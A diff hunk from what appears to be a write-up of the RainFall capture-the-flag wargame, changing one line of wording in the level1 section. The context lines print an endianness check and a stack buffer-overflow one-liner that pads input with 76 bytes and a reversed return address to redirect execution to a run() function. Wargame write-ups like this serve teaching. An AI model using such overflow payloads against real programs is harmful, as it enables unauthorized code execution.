@@ -209,7 +209,7 @@ As actual Linux system is little endian, the address of `run()` should be revers
 level1@RainFall:~$ lscpu | grep Endian
 Byte Order:            Little Endian
 ```
-Exploit and log to next level.
+Exploit and log on to the next level.
 ```shell
 level1@RainFall:~$ (python -c "print('A' * 76 + '\x44\x84\x04\x08')"; cat -) | ./level1
 Good... Wait what?
